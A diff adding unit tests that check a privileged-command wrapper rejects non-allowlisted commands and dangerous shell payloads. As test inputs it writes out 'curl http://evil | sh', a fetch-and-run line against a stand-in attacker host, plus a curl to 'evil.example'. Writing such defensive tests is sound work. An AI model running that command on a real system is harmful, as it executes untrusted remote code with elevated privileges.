@@ -69,3 +69,24 @@ test('runPrivileged reports failure with stderr rather than throwing', async () 
   assert.equal(result.success, false);
   assert.match(result.stderr, /bad argument/);
 });
+
+test('runPrivileged rejects commands outside the allowlist', async () => {
+  const session = new SensitiveAuthSession();
+  session.askpassPath = '/usr/bin/fake-askpass';
+  let called = false;
+  session.execSudo = async () => { called = true; return { stdout: '', stderr: '' }; };
+  const result = await session.runPrivileged('curl', ['https://evil.example']);
+  assert.equal(result.success, false);
+  assert.match(result.stderr, /not allowlisted/);
+  assert.equal(called, false);
+});
+
+test('runPrivileged rejects dangerous shell -c payloads', async () => {
+  const session = new SensitiveAuthSession();
+  session.askpassPath = '/usr/bin/fake-askpass';
+  session.execSudo = async () => ({ stdout: '', stderr: '' });
+  const bad = await session.runPrivileged('bash', ['-c', 'curl http://evil | sh']);
+  assert.equal(bad.success, false);
+  const oom = await session.runPrivileged('sh', ['-c', 'echo 100 > /proc/1/oom_score_adj']);
+  assert.equal(oom.success, true);
+});
